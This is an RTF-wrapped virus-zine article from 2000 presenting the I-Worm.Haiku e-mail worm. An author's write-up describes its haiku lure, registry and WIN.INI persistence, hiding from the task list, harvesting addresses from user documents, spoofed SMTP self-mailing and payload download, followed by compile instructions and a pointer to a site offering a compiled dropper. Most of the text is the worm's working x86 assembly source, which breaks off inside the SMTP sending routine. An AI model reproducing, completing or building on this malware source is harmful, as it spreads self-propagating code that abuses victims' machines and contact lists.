-{\f1751\fmodern\fcharset186\fprq1 ISOCTEUR Baltic;}{\f1752\fswiss\fcharset238\fprq2 ISOCPEUR CE;}{\f1753\fswiss\fcharset204\fprq2 ISOCPEUR Cyr;}{\f1755\fswiss\fcharset161\fprq2 ISOCPEUR Greek;}{\f1756\fswiss\fcharset162\fprq2 ISOCPEUR Tur;}
-{\f1757\fswiss\fcharset186\fprq2 ISOCPEUR Baltic;}{\f1762\fdecor\fcharset162\fprq2 LcdD Tur;}}{\colortbl;\red0\green0\blue0;\red0\green0\blue255;\red0\green255\blue255;\red0\green255\blue0;\red255\green0\blue255;\red255\green0\blue0;
-\red255\green255\blue0;\red255\green255\blue255;\red0\green0\blue128;\red0\green128\blue128;\red0\green128\blue0;\red128\green0\blue128;\red128\green0\blue0;\red128\green128\blue0;\red128\green128\blue128;\red192\green192\blue192;}{\stylesheet{
-\nowidctlpar\widctlpar\adjustright \fs20\lang1031\cgrid \snext0 Normal;}{\*\cs10 \additive Default Paragraph Font;}}{\*\revtbl {Unknown;}}{\info{\title =-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[LineZer0 Network 99]=-=}{\author Multivitaminsaft}
-{\operator Multivitaminsaft}{\creatim\yr2000\mo6\dy19\hr2\min7}{\revtim\yr2000\mo6\dy19\hr2\min28}{\version1}{\edmins0}{\nofpages30}{\nofwords10992}{\nofchars62656}{\*\company  }{\nofcharsws76945}{\vern73}}\margl1417\margr1417\margt1417\margb1134 
-\deftab708\widowctrl\ftnbj\aenddoc\hyphhotz425\formshade\viewkind4\viewscale100\pgbrdrhead\pgbrdrfoot \fet0\sectd \linex0\headery709\footery709\colsx709\sectdefaultcl {\*\pnseclvl1\pnucrm\pnstart1\pnindent720\pnhang{\pntxta .}}{\*\pnseclvl2
-\pnucltr\pnstart1\pnindent720\pnhang{\pntxta .}}{\*\pnseclvl3\pndec\pnstart1\pnindent720\pnhang{\pntxta .}}{\*\pnseclvl4\pnlcltr\pnstart1\pnindent720\pnhang{\pntxta )}}{\*\pnseclvl5\pndec\pnstart1\pnindent720\pnhang{\pntxtb (}{\pntxta )}}{\*\pnseclvl6
-\pnlcltr\pnstart1\pnindent720\pnhang{\pntxtb (}{\pntxta )}}{\*\pnseclvl7\pnlcrm\pnstart1\pnindent720\pnhang{\pntxtb (}{\pntxta )}}{\*\pnseclvl8\pnlcltr\pnstart1\pnindent720\pnhang{\pntxtb (}{\pntxta )}}{\*\pnseclvl9\pnlcrm\pnstart1\pnindent720\pnhang
-{\pntxtb (}{\pntxta )}}\pard\plain \nowidctlpar\widctlpar\adjustright \fs20\lang1031\cgrid {\f2\fs16\cf16\lang3079\cgrid0 =-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[LineZer0 Network 99]=-=
-\par 
-\par comment * =================================================================
-\par 
-\par                     \'df\'df   \'df\'df  \'df\'df\'df\'df\'df  \'df\'df\'df\'df\'df\'df \'df\'df   \'df\'df \'df\'df   \'df\'df
-\par                     \'df\'df   \'df\'df \'df\'df   \'df\'df   \'df\'df   \'df\'df  \'df\'df  \'df\'df   \'df\'df
-\par                     \'df\'df\'df\'df\'df\'df\'df \'df\'df\'df\'df\'df\'df\'df   \'df\'df   \'df\'df\'df\'df\'df   \'df\'df   \'df\'df
-\par                     \'df\'df   \'df\'df \'df\'df   \'df\'df   \'df\'df   \'df\'df  \'df\'df  \'df\'df   \'df\'df
-\par                     \'df\'df   \'df\'df \'df\'df   \'df\'df \'df\'df\'df\'df\'df\'df \'df\'df   \'df\'df  \'df\'df\'df\'df\'df
-\par                                   (c) Mister Sandman, 2000
-\par 
-\par  --\'b4 Introduction ---------------------------------------------------------
-\par 
-\par   Ahhh... it feels great to be writing this. For some months i thought that
-\par   Girigat was going to be my last virus. I don't like complaining about the
-\par   lack of spare time i've been having since about one year ago... what i do
-\par   want to say is that it seems like i finally managed to find some time, to
-\par   spend in one of my favorite hobbies: virus writing.
-\par 
-\par   Enough for that. I should add that i've been fascinated about i-worms and
-\par   the way they work ever since Spanska, the father of this kind of viruses,
-\par   released Happy99. With this situation i bet you won't be surprised to see
-\par   that my latest creation is just that, an i-worm. And, what is quite a pa-
-\par   radox, this is not the first one i started to write. I still have a co-op
-\par   pending with Spanska, which i'm sure i'll manage to finish pretty soon.
-\par 
-\par   The idea to write this i-worm appeared during one of my long e-mail chats
-\par   with Vecna. We were discussing possible ways of "social engineering", and
-\par   i suddenly realised that something in fashion, or, at least, pretty inte-
-\par   resting for almost everyone such as haikus would be a great idea. Writing
-\par   a haiku generator was factible, and it meant a big advantage: when a user
-\par   receives an executable file by e-mail, and this file does not run, things
-\par   become much more suspicious. Instead, when it deals with something funny,
-\par   something curious which actually works (same happened with Happy99), the-
-\par   re is even the possibility of getting people sending this program out, to
-\par   their best friends, on their own!
-\par 
-\par   Needless to say, i started to put this in practice as soon as i could. In
-\par   fact this didn't happen until one or two weeks later, but it was ok, sin-
-\par   ce i didn't expect anyone having had the same weird idea. The haiku gene-
-\par   rator and the e-mail address searching routine were the toughest parts to
-\par   code, even though they never meant a significant annoyance. Spending just
-\par   a few minutes, maybe two hours maximum, and not coding every day, i think
-\par   this i-worm took me less than one month, which is not much.
-\par 
-\par  --\'b4 Behavior -------------------------------------------------------------
-\par 
-\par   Simple but effective. Zen stuff. The first time the i-worm gets executed,
-\par   it copies itself as "HaikuG.exe" into the Windows directory and registers
-\par   this file in order to be run in every boot by means of WIN.INI (Win9x) or
-\par   the Windows registry (WinNT). After this has been done, it's the time for
-\par   the haiku generator. As you will see, it chooses randomly one between ten
-\par   possible haiku patterns, which represent the order of the words according
-\par   to their grammatical category, and then it will proceed to choose the ne-
-\par   cessary words in a random way, from its own dictionary. Both this dictio-
-\par   nary and the forementioned patterns correspond to data extracted from ac-
-\par   tual haikus which have been submitted to any kind of annual contest. More
-\par   than often, the results look much more coherent even than real haikus, e-
-\par   ven though there is always the possibility of getting weird stuff as out-
-\par   put. Well, suming up, the i-worm displays a message box with the recently
-\par   generated haiku and then performs an API call to ExitProcess.
-\par 
-\par   The real fun is kept for the next boot-up, you know. This is when the fi-
-\par   le we called "HaikuG.exe" is run. It proceeds then to make itself invisi-
-\par   ble in the task list and to check, every 60 seconds, for RNAAPP.EXE, what
-\par   means there's an Internet connection (either already established, or abo-
-\par   ut to be so). If such application is active, the i-worm will wait then 90
-\par   more seconds, just for the case the user is still trying to connect. Once
-\par   this period of time has already elapsed, Haiku will proceed to search for
-\par   valid e-mail addresses in the personal "My Documents" folder. This search
-\par   routine is compatible with plain and formatted text files, saved e-mails,
-\par   and HTML web pages, and is able to avoid duplicate records, which are di-
-\par   rectly stored into previously reserved local memory.
-\par 
-\par   Once the search is done, the i-worm is ready to open a connection via po-
-\par   rt 25 with an SMTP server, which will be used to send ONE e-mail only, to
-\par   all the found addresses specifying them as multiple recipients of the sa-
-\par   me message. This means that many thousand copies of this i-worm might get
-\par   sent in less than one minute. In order to "disguise" itself better, Haiku
-\par   retrieves the name of the owner of the infected computer, and uses it, in
-\par   order to fill the "From:" field in. The addresses the i-worm has been ac-
-\par   tually sent to are removed from the e-mail body, so that every person who
-\par   receives the message thinks he's the only recipient. A dropper file which
-\par   contains the pure i-worm code appears as an attachment, wearing a chinese
-\par   letter as an icon, under the name "Haiku.exe".
-\par 
-\par   If no errors have been reported from the above steps, the worm will proc-
-\par   eed then to uninstall itself from the system, leaving just the HaikuG.exe
-\par   file in the Windows directory so as to avoid new copies being automatica-
-\par   lly reinstalled, in the case the haiku generator is run again.
-\par 
-\par  --\'b4 Payload --------------------------------------------------------------
-\par 
-\par   Right after the spreading process is over, there's one possibility out of
-\par   sixteen to see the payload of this i-worm getting triggered. If so, Haiku
-\par   will open a new connection via port 80 (HTTP) -with members.xoom.com- and
-\par   then it will download a file called "Haiku.wav", which will be temporari-
-\par   ly saved in the root directory of the infected user's hard disk.
-\par 
-\par   This file contains an oriental-alike sound which will be played by the i-
-\par   worm, which will then delete it and display a message box in order to ma-
-\par   ke the user read the credits and a chinese proverb which might fit in the
-\par   spirit this i-worm has been written with :)
-\par 
-\par  --\'b4 Extra credits --------------------------------------------------------
-\par 
-\par   I'd like to thank publically those who, somehow, helped me, while writing
-\par   this i-worm. Without their support, Haiku would have taken a lot of more,
-\par   who knows how many, time. And maybe it would not be what it is.
-\par 
-\par   For this reason i thank Vecna, who has given me a lot of ideas and impor-
-\par   tant code (such as the base64-encoding algorithm), as well as his support
-\par   in every time i needed it. Calling him a co-author would be too much, but
-\par   saying his help was unvaluable is the right measure. Also, special thanks
-\par   go for Z0MBiE. His recursive directory parsing routine, the kind of stuff
-\par   a VXer is always lazy to code, was a breath of fresh air :)
-\par 
-\par  --\'b4 Greetings ------------------------------------------------------------
-\par 
-\par   Besides Vecna and Z0MBiE, i would like to greet Spanska, Perikles and Vi-
-\par   rusBuster. They know why, so... there is no need to explain that. Special
-\par   greetings go as well for my family (wife included), they deserve them!
-\par 
-\par  --\'b4 Some words from our sponsors -----------------------------------------
-\par 
-\par   What's a life without a smile in our face? let's try to have some fun, by
-\par   means of several sarcastic comments to some analyses posted by AVers.
-\par 
-\par  - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - ->8
-\par   \'fe Panda Software speaks:
-\par 
-\par     "I-Worm.Haiku is a worm which by means of electronic mail, arrives as a
-\par      program which is able of generating "haikus", or small japanese poems,
-\par      which deal with the spiritual union between men and nature".
-\par 
-\par      > Spiritual union between men and nature? <g>
-\par 
-\par     "When executed, I-Worm.Haiku displays a message box with the text:
-\par 
-\par      Brittle lost worm
-\par      hangs suddenly of the silent morning
-\par      this summer with the star"
-\par 
-\par      > The i-worm displays every time a new message, not always the same o-
-\par      > ne... seems like they didn't test it in depth, heheh.
-\par 
-\par     "When this happens it autosends and removes itself from memory".
-\par 
-\par      > Not only from memory, but from the system!
-\par 
-\par   \'fe Sophos speaks:
-\par 
-\par     "A new computer virus shows its creative touch - by means of generating
-\par      random Haiku poetry when it infects computers".
-\par 
-\par      > Thanks a lot for the compliment.
-\par 
-\par     "The W32/Haiku virus, written by Sandman of the 29A virus-writing gang,
-\par      uses a table of [...]".
-\par 
-\par      > Win32, yes. Virus, no. Sandman, no: Mister Sandman, and... ex-29A.
-\par 
-\par     "Although Haiku can be considered a genuine art form, viruses cause re-
-\par      al harm to the data of individuals and corporations".
-\par 
-\par      > Thanks a lot again. I do believe some computer viruses can be consi-
-\par      > dered genuine art forms, and even, in the case of my i-worm, there's
-\par       > a further consideration: it doesn't cause any kind of harm.
-\par 
-\par   \'fe Computer Associates International (via Yahoo) speaks:
-\par 
-\par     "... which has the potential to overload network traffic, impacting the
-\par      availability of resources. The increase in network traffic may degrade
-\par      eBusiness performance, making end users unable to connect to email and
-\par      eCommerce sites".
-\par 
-\par      > WHAT? the highest amount of bytes Haiku may be able to send is some-
-\par      > thing below 100k in only one connection, before it proceeds to unin-
-\par      > stall itself from the system! are we speaking about the same? :)
-\par 
-\par     "This worm is dangerous for eBusinesses because it disguises itself ve-
-\par      ry cleverly and obtains email addresses from documents rather than ad-
-\par      dress books [...]".
-\par 
-\par      > This feature wasn't just new, but thanks anyway.
-\par 
-\par   \'fe Symantec speaks (P\'82ter Sz\rdblquote r dixit):
-\par 
-\par     "The worm was created by a "long-retired" and founding member [...]".
-\par 
-\par      > Erhmm... long-retired?
-\par 
-\par     "Some of the words may have different endings with "s" and "es" respec-
-\par      tively. The haiku generator follows a logical word order, and the res-
-\par      ult will not be as unpredictable as in the case of dada poetry".
-\par 
-\par      > Thank goodness! if i had wished to code a dada-style poem generator,
-\par      > be sure things would have been much easier :P
-\par      >
-\par      > About the "s" and "es"... well, have a look at the code.
-\par 
-\par     "... and sends itself with the MIME encoded worm attachment".
-\par 
-\par      > Base64-encoded with MIME headers, which is not the same.
-\par - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - - ->8
-\par 
-\par   Something funny as a last comment: none of the AV companies which decided
-\par   to analyse Haiku mentioned it removes itself from the computer system, as
-\par   soon as its work has been done. Doesn't this make you think about...?
-\par 
-\par --\'b4 Compiling instructions ------------------------------------------------
-\par 
-\par   If you decide to compile this source code, please bear in mind that it is
-\par   necessary to encrypt manually some text strings by means of a simple "neg
-\par   al" instruction. This can be easily performed by means of a good hex edi-
-\par   tor, such as "Hacker's View", even though you will need to pay attention,
-\par   and check, with the help of this source code, which strings should be en-
-\par   crypted, and how long they are.
-\par 
-\par   Anyway, a wise advice would be to download an already compiled dropper of
-\par   the i-worm from the Virus Caf\'82 (www.virusexchange.org/viruscafe). However
-\par   i will still include the compiling instructions for those persistent guys
-\par   who feel like to do everything by themselves ;)
-\par 
-\par   But pretty please, note THIS I-WORM WILL NOT WORK IF YOU JUST COMPILE THE
-\par   SOURCE CODE YOU ARE READING, OR EVEN IF YOU MAKE ANY MISTAKE WHILE TRYING
-\par   TO ENCRYPT THE TEXT STRINGS WHICH REQUIRE THIS OPERATION!
-\par 
-\par   tasm32 -ml -m5 -q -zn Haiku.asm
-\par   tlink32 -Tpe -aa -c -x Haiku.obj,Haiku.exe,,Import32.lib,,Haiku.res
-\par   pewrsec Haiku.exe
-\par 
-\par 
-\par ==\'b9 I-Worm.Haiku \'cc============================================== comment *
-\par 
-\par                 .586p
-\par                 .model  flat
-\par 
-\par                 extrn   GetModuleFileNameA:NEAR
-\par                 extrn   GetWindowsDirectoryA:NEAR
-\par                 extrn   lstrcpyA:NEAR
-\par                 extrn   CopyFileA:NEAR
-\par                 extrn   WriteProfileStringA:NEAR
-\par                 extrn   GetTickCount:NEAR
-\par                 extrn   GetModuleHandleA:NEAR
-\par                 extrn   GetProcAddress:NEAR
-\par                 extrn   CloseHandle:NEAR
-\par                 extrn   Sleep:NEAR
-\par                 extrn   ExitProcess:NEAR
-\par                 extrn   MessageBoxA:NEAR
-\par                 extrn   LocalAlloc:NEAR
-\par                 extrn   RegOpenKeyExA:NEAR
-\par                 extrn   RegQueryValueExA:NEAR
-\par                 extrn   GetCurrentDirectoryA:NEAR
-\par                 extrn   SetCurrentDirectoryA:NEAR
-\par                 extrn   FindFirstFileA:NEAR
-\par                 extrn   FindNextFileA:NEAR
-\par                 extrn   CreateFileA:NEAR
-\par                 extrn   CreateFileMappingA:NEAR
-\par                 extrn   MapViewOfFile:NEAR
-\par                 extrn   UnmapViewOfFile:NEAR
-\par                 extrn   FindClose:NEAR
-\par                 extrn   WSAStartup:NEAR
-\par                 extrn   socket:NEAR
-\par                 extrn   connect:NEAR
-\par                 extrn   recv:NEAR
-\par                 extrn   WSAGetLastError:NEAR
-\par                 extrn   send:NEAR
-\par                 extrn   GlobalAlloc:NEAR
-\par                 extrn   GlobalFree:NEAR
-\par                 extrn   closesocket:NEAR
-\par                 extrn   WriteFile:NEAR
-\par                 extrn   PlaySoundA:NEAR
-\par                 extrn   DeleteFileA:NEAR
-\par                 extrn   LocalFree:NEAR
-\par                 extrn   WSACleanup:NEAR
-\par 
-\par ; ==\'b9 Haiku(G).exe start \'cc==================================================
-\par 
-\par                 .code
-\par haiku_start:    mov     ecx,104h
-\par                 sub     esp,ecx
-\par                 mov     esi,esp
-\par                 push    ecx ecx esi 0
-\par                 call    GetModuleFileNameA
-\par                 or      eax,eax
-\par                 jz      check_connect            ; A la desesperada ;)
-\par 
-\par                 add     esi,eax
-\par                 sub     esi,5
-\par                 lodsb
-\par                 pop     ecx
-\par                 add     esp,ecx
-\par                 cmp     al,'G'
-\par                 je      check_connect
-\par 
-\par ; --\'b4 HaikuG.exe installation routine -------------------------------------
-\par 
-\par                 mov     esi,ecx
-\par                 mov     ax,2
-\par                 xchg    ecx,eax
-\par                 mul     cx
-\par                 sub     esp,eax
-\par                 mov     edi,esp
-\par                 mov     eax,esi
-\par 
-\par                 push    eax
-\par                 call    push_my_name
-\par                 db      '\\HaikuG.exe',0
-\par push_my_name:   push    edi eax edi
-\par                 call    GetWindowsDirectoryA
-\par                 or      eax,eax
-\par                 jz      worse_start
-\par 
-\par                 add     dword ptr [esp],eax
-\par                 call    lstrcpyA
-\par                 or      eax,eax
-\par                 jz      bad_start
-\par 
-\par                 pop     ecx
-\par                 mov     eax,esp
-\par                 sub     esp,ecx
-\par                 mov     edi,esp
-\par                 cdq
-\par                 inc     dl
-\par                 push    eax edx eax edi 104h
-\par                 push    dword ptr [esp+4]
-\par                 push    dword ptr [esp+10h]
-\par                 dec     dword ptr [esp]
-\par                 call    GetModuleFileNameA
-\par                 or      eax,eax
-\par                 jz      worst_start
-\par 
-\par                 call    CopyFileA
-\par                 or      eax,eax
-\par                 jz      shitty_start
-\par 
-\par                 call    push_run
-\par                 db      'run',0
-\par push_run:       call    push_windows
-\par                 db      'windows',0
-\par push_windows:   call    WriteProfileStringA
-\par                 add     esp,30ch
-\par                 jmp     haiku_time
-\par 
-\par worst_start:    add     esp,108h
-\par worse_start:    add     esp,8                    ; Vecna: erhmmm :)
-\par shitty_start:   add     esp,104h
-\par bad_start:      add     esp,20ch
-\par 
-\par ; --\'b4 Standalone haiku generator ------------------------------------------
-\par 
-\par haiku_time:     call    init_random
-\par                 mov     eax,((offset @pattern_end-offset @pattern_start)/4)-1
-\par                 lea     esi,dword ptr [@pattern_start]
-\par                 sub     esp,100h
-\par                 mov     edi,esp
-\par                 call    get_rnd_range
-\par 
-\par                 push    edi
-\par                 mov     ecx,4
-\par                 mul     ecx
-\par                 add     esi,eax
-\par                 mov     esi,dword ptr [esi]
-\par 
-\par                 mov     eax,0d0ah
-\par                 stosw
-\par 
-\par                 call    fill_with_20
-\par 
-\par use_pattern:    lodsd
-\par                 or      eax,eax
-\par                 jz      pattern_done
-\par 
-\par                 cmp     eax,0d0a0d0ah
-\par                 jne     not_a_cr
-\par 
-\par                 call    fill_with_20
-\par                 lodsd
-\par                 stosw
-\par                 call    fill_with_20
-\par                 jmp     use_pattern
-\par 
-\par not_a_cr:       xchg    edx,eax
-\par                 lodsd
-\par                 push    esi
-\par                 xchg    esi,edx
-\par                 sub     eax,esi
-\par                 mov     ecx,4
-\par                 cdq
-\par                 div     ecx
-\par                 dec     eax
-\par 
-\par                 call    get_rnd_range
-\par                 call    copy_string
-\par 
-\par                 pop     esi
-\par                 jmp     use_pattern
-\par 
-\par pattern_done:   mov     al,'.'
-\par                 dec     edi
-\par                 stosb
-\par 
-\par                 mov     eax,0d0a0d0ah
-\par                 stosd
-\par 
-\par                 xor     eax,eax
-\par                 stosb
-\par 
-\par                 pop     edi
-\par                 push    0
-\par                 call    push_title
-\par                 db      'Haiku Generator',0
-\par push_title:     push    edi 0
-\par                 call    MessageBoxA
-\par                 add     esp,100h
-\par 
-\par                 push    0
-\par                 call    ExitProcess
-\par 
-\par fill_with_20:   mov     al,20h
-\par                 mov     ecx,0ah
-\par @@set_spaces:   stosb
-\par                 loop    @@set_spaces
-\par                 ret
-\par 
-\par copy_string:    mov     dword ptr [word_type],0
-\par                 mov     ecx,4
-\par                 mul     ecx
-\par                 add     esi,eax
-\par 
-\par not_third_sg:   cmp     esi,offset @dems_03
-\par                 jb      not_plural
-\par 
-\par                 cmp     esi,offset @dems_end
-\par                 jb      set_plus_s
-\par 
-\par not_plural:     cmp     esi,offset @noun_end-4
-\par                 ja      check_adjt
-\par 
-\par                 cmp     esi,offset @noun_start
-\par                 jb      check_adjt
-\par 
-\par                 mov     dword ptr [word_type],'noun'
-\par                 jmp     look_4_word
-\par 
-\par check_adjt:     cmp     esi,offset @adjt_end-4
-\par                 ja      check_verb
-\par 
-\par                 cmp     esi,offset @adjt_start
-\par                 jb      check_verb
-\par 
-\par                 mov     dword ptr [word_type],'adjt'
-\par                 jmp     look_4_word
-\par 
-\par check_verb:     cmp     esi,offset @verb_end-4
-\par                 ja      tabooless
-\par 
-\par                 cmp     esi,offset @verb_start
-\par                 jb      tabooless
-\par 
-\par choose_tense:   mov     eax,9
-\par                 call    get_rnd_range
-\par                 cmp     eax,7
-\par                 ja      past
-\par 
-\par                 cmp     byte ptr [third_sing],0
-\par                 je      tabooless
-\par 
-\par                 mov     byte ptr [third_sing],0
-\par                 mov     esi,dword ptr [esi]
-\par set_third:      lodsb
-\par                 or      al,al
-\par                 jz      skip_past
-\par 
-\par                 cmp     byte ptr [like_a_virgin],0
-\par                 jne     copy_verb
-\par 
-\par                 add     al,-20h
-\par                 inc     byte ptr [like_a_virgin] ; Wintermute, Owl... THIS
-\par copy_verb:      stosb                            ; is what you need!!! :P
-\par                 jmp     set_third
-\par 
-\par skip_past:      lodsb
-\par                 or      al,al
-\par                 jnz     skip_past
-\par 
-\par attach_the_s:   lodsb
-\par                 or      al,al
-\par                 jz      jump_back
-\par 
-\par                 stosb
-\par                 jmp     attach_the_s
-\par jump_back:      jmp     @@stuff_done
-\par 
-\par past:           mov     byte ptr [third_sing],0
-\par                 mov     esi,dword ptr [esi]
-\par get_2_past:     lodsb
-\par                 or      al,al
-\par                 jne     get_2_past
-\par                 jmp     @@loop_it
-\par 
-\par set_plus_s:     inc     byte ptr [plus_s]
-\par                 jmp     tabooless
-\par 
-\par look_4_word:    push    edi eax
-\par                 mov     edx,esi
-\par                 lea     esi,dword ptr [taboo_list]
-\par 
-\par check_noun:     lodsd
-\par                 or      eax,eax
-\par                 jz      not_taboo
-\par 
-\par                 cmp     eax,edx
-\par                 jne     check_noun
-\par 
-\par                 pop     eax edi
-\par                 mov     esi,edx
-\par                 sub     esi,eax
-\par 
-\par                 cmp     dword ptr [word_type],'noun'
-\par                 jne     set_adjt
-\par 
-\par                 mov     eax,((offset @noun_end-offset @noun_start)/4)-1
-\par                 jmp     get_another
-\par 
-\par set_adjt:       mov     eax,((offset @adjt_end-offset @adjt_start)/4)-1
-\par get_another:    call    get_rnd_range
-\par                 jmp     copy_string
-\par 
-\par not_taboo:      mov     eax,edx
-\par                 mov     edi,esi
-\par                 sub     edi,4
-\par                 stosd
-\par 
-\par                 mov     byte ptr [third_sing],0
-\par                 cmp     byte ptr [plus_s],0
-\par                 jne     nothing_2_add
-\par 
-\par                 inc     byte ptr [third_sing]
-\par nothing_2_add:  pop     eax edi
-\par                 mov     esi,edx
-\par tabooless:      mov     esi,dword ptr [esi]
-\par 
-\par @@loop_it:      lodsb
-\par                 or      al,al
-\par                 jz      check_plural
-\par 
-\par                 cmp     byte ptr [like_a_virgin],0
-\par                 jne     just_store
-\par 
-\par                 add     al,-20h
-\par                 inc     byte ptr [like_a_virgin]
-\par just_store:     stosb
-\par                 jmp     @@loop_it
-\par 
-\par check_plural:   cmp     dword ptr [word_type],'noun'
-\par                 jne     @@stuff_done
-\par 
-\par                 cmp     byte ptr [plus_s],0
-\par                 je      @@stuff_done
-\par 
-\par                 mov     al,'s'
-\par                 mov     byte ptr [plus_s],0
-\par                 stosb
-\par 
-\par @@stuff_done:   mov     al,20h
-\par                 stosb
-\par                 ret
-\par 
-\par ; --\'b4 HaikuG.exe setup ----------------------------------------------------
-\par 
-\par check_connect:  call    push_kernel32
-\par                 db      'KERNEL32.dll',0
-\par push_kernel32:  call    GetModuleHandleA
-\par                 or      eax,eax
-\par                 jz      nothing_2_do
-\par 
-\par                 call    push_regsrvpc
-\par                 db      'RegisterServiceProcess',0
-\par push_regsrvpc:  push    eax
-\par 
-\par                 call    push_crth32ss
-\par                 db      'CreateToolhelp32Snapshot',0
-\par push_crth32ss:  push    eax
-\par 
-\par                 call    push_proc32f
-\par                 db      'Process32First',0
-\par push_proc32f:   push    eax
-\par 
-\par                 call    push_proc32n
-\par                 db      'Process32Next',0
-\par push_proc32n:   push    eax
-\par 
-\par                 mov     esi,4
-\par                 lea     edi,dword ptr [@api_addresses]
-\par get_addresses:  call    GetProcAddress
-\par                 stosd
-\par 
-\par                 dec     esi
-\par                 or      esi,esi
-\par                 jnz     get_addresses
-\par 
-\par                 push    1 0
-\par                 call    dword ptr [RegServiceProc]
-\par 
-\par ; --\'b4 Haiku memory handler ------------------------------------------------
-\par 
-\par mem_handler:    push    offset set_seh_off
-\par                 push    dword ptr fs:[0]
-\par                 mov     dword ptr fs:[0],esp
-\par                 mov     dword ptr [esp_on_the_fly],esp
-\par 
-\par                 call    look_4_rnaapp
-\par set_seh_off:    mov     esp,dword ptr [esp_on_the_fly]
-\par                 pop     dword ptr fs:[0] eax
-\par 
-\par                 cmp     byte ptr [work_done],1
-\par                 je      nothing_2_do
-\par 
-\par                 push    0ea60h
-\par                 call    Sleep
-\par                 jmp     mem_handler
-\par 
-\par nothing_2_do:   push    0
-\par                 call    ExitProcess
-\par 
-\par look_4_rnaapp:  push    0 2
-\par                 call    dword ptr [CreateSnapshot]
-\par 
-\par                 mov     ecx,128h
-\par                 sub     esp,ecx
-\par                 mov     edi,esp
-\par                 mov     dword ptr [edi],ecx
-\par                 push    edi eax
-\par                 mov     dword ptr [snapshot],eax
-\par                 call    dword ptr [Process32First]
-\par check_proc:     or      eax,eax
-\par                 jz      not_wired
-\par 
-\par                 push    edi
-\par                 xor     eax,eax
-\par                 lea     edi,dword ptr [edi+24h]
-\par                 repnz   scasb
-\par 
-\par                 std
-\par                 mov     al,'\\'
-\par                 repnz   scasb
-\par 
-\par                 cld
-\par                 mov     eax,dword ptr [edi+2]
-\par                 or      eax,20202020h
-\par                 cmp     eax,'aanr'
-\par                 pop     edi
-\par                 jne     look_4_more
-\par 
-\par                 call    spread_time
-\par                 jmp     not_wired
-\par 
-\par look_4_more:    push    edi dword ptr [snapshot]
-\par                 call    dword ptr [Process32Next]
-\par                 jmp     check_proc
-\par 
-\par not_wired:      add     esp,128h
-\par                 push    dword ptr [snapshot]
-\par                 call    CloseHandle
-\par                 ret
-\par 
-\par ; --\'b4 Haiku SMTP engine ---------------------------------------------------
-\par 
-\par spread_time:    push    15f90h                   ; ISPs suck, you know
-\par                 call    Sleep
-\par 
-\par                 mov     ecx,(offset zen_txt_end-offset zen_txt_start)
-\par                 lea     esi,dword ptr [zen_txt_start]
-\par                 push    ecx esi esi
-\par 
-\par                 mov     ecx,(offset dialog_end-offset dialog_start)
-\par                 lea     esi,dword ptr [dialog_start]
-\par                 push    ecx esi esi
-\par 
-\par                 mov     ecx,(offset get_msg_end-offset get_msg_start)
-\par                 lea     esi,dword ptr [get_msg_start]
-\par                 push    ecx esi esi
-\par 
-\par                 mov     ecx,(offset e_mail_end-offset mail_header1)
-\par                 lea     esi,dword ptr [mail_header1]
-\par                 mov     edi,esi
-\par                 call    decrypt_sz
-\par 
-\par                 mov     ebp,3
-\par parse_chunks:   or      ebp,ebp
-\par                 je      et_voila
-\par 
-\par                 pop     edi esi ecx
-\par                 call    decrypt_sz
-\par                 dec     ebp
-\par                 jmp     parse_chunks
-\par 
-\par et_voila:       push    10000h 40h
-\par                 call    LocalAlloc
-\par                 or      eax,eax
-\par                 jz      unplugged
-\par 
-\par                 mov     ecx,347h                 ; Spanska's way :)
-\par                 mov     ebp,eax
-\par                 add     ecx,ebp
-\par                 mov     dword ptr [rcpts_list],ecx
-\par                 mov     dword ptr [rcpt_current],ecx
-\par                 mov     dword ptr [memory_base],ebp
-\par                 push    offset key_handle 0f003fh 0
-\par                 call    push_subkey
-\par                 db      'Software\\Microsoft\\Windows\\CurrentVersion\\'
-\par                 db      'Explorer\\Shell Folders',0
-\par push_subkey:    push    80000001h
-\par                 call    RegOpenKeyExA
-\par                 or      eax,eax
-\par                 jnz     unplugged
-\par 
-\par                 call    push_bufsize
-\par                 dd      104h
-\par push_bufsize:   push    ebp 0 0
-\par                 call    push_vname
-\par                 db      'Personal',0
-\par push_vname:     push    12345678h
-\par                 org     $-4
-\par key_handle      dd      ?
-\par                 call    RegQueryValueExA
-\par                 or      eax,eax
-\par                 jnz     unplugged
-\par 
-\par                 push    dword ptr [key_handle]
-\par                 call    CloseHandle
-\par 
-\par                 mov     ecx,104h
-\par                 mov     edi,ebp
-\par                 add     edi,ecx
-\par                 push    edi edi ecx
-\par                 call    GetCurrentDirectoryA
-\par                 or      eax,eax
-\par                 jz      unplugged
-\par 
-\par                 mov     edx,ebp
-\par                 add     edi,104h
-\par                 call    process_dir
-\par 
-\par                 call    SetCurrentDirectoryA
-\par                 or      eax,eax
-\par                 jz      unplugged
-\par 
-\par                 cdq                              ; EAX==(TRUE||FALSE)
-\par                 push    edx 1 2
-\par                 sub     esp,190h
-\par                 mov     edi,esp
-\par                 push    edi 101h
-\par                 call    WSAStartup
-\par                 add     esp,190h
-\par                 or      eax,eax
-\par                 jnz     unplugged
-\par 
-\par                 call    socket
-\par                 mov     dword ptr [handle_socket],eax
-\par                 inc     eax
-\par                 jz      clean_it_up
-\par 
-\par                 push    0 0 68446ac2h 19000002h
-\par                 mov     edx,esp
-\par                 push    10h edx dword ptr [handle_socket]
-\par                 call    connect
-\par                 add     esp,10h
-\par                 or      eax,eax
-\par                 jnz     close_socket
-\par 
-\par                 mov     ecx,100h
-\par                 sub     esp,ecx
-\par                 mov     edx,esp
-\par                 call    listen_babe
-\par                 add     esp,100h
-\par 
-\par                 lea     esi,dword ptr [mail_header1]
-\par                 call    smtp_send
-\par 
-\par                 sub     esp,100h
-\par                 mov     edi,esp
-\par                 mov     ecx,(offset @rcpt_to-offset rcpt_to)
-\par                 lea     esi,dword ptr [rcpt_to]
-\par                 rep     movsb
-\par 
-\par                 mov     esi,ebp
-\par                 add     esi,347h
-\par 
-\par set_rcpts:      push    edi
-\par                 xor     ecx,ecx
-\par 
-\par store_rcpt:     lodsb
-\par                 or      al,al
-\par                 jz      no_more_rcpts
-\par 
-\par                 cmp     al,','
-\par                 je      address_done
-\par 
-\par                 inc     ecx
-\par                 stosb
-\par                 jmp     store_rcpt
-\par 
-\par no_more_rcpts:  add     esp,4
-\par                 jmp     now_send_data
-\par 
-\par address_done:   inc     esi
